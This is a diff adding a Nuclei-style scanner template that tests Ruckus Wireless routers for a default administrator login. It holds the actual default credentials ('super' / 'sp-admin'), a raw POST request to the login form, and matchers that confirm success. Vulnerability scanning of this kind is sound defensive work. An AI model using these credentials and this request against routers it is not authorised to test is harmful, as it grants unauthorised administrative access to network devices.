@@ -1,0 +1,46 @@
+id: ruckus-wireless-default-login
+name: Ruckus Wireless - Default Login
+author: pussycat0x
+severity: critical
+description: Ruckus Wireless router contains a default admin login vulnerability. An attacker can obtain access to user accounts and access sensitive information, modify data, and/or execute unauthorized operations.
+tags:
+- default-login
+- router
+- ruckus
+- vuln
+- nuclei
+references:
+- https://docs.commscope.com/bundle/fastiron-08092-securityguide/page/GUID-32D3BB01-E600-4FBE-B555-7570B5024D34.html
+info:
+  cwe-id: CWE-1391
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /forms/doLogin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    login_username={{username}}&password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - super
+    password:
+    - sp-admin
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <title>Ruckus Wireless Admin</title>
+    - /status/device.asp
+  - type: status
+    status:
+    - 200
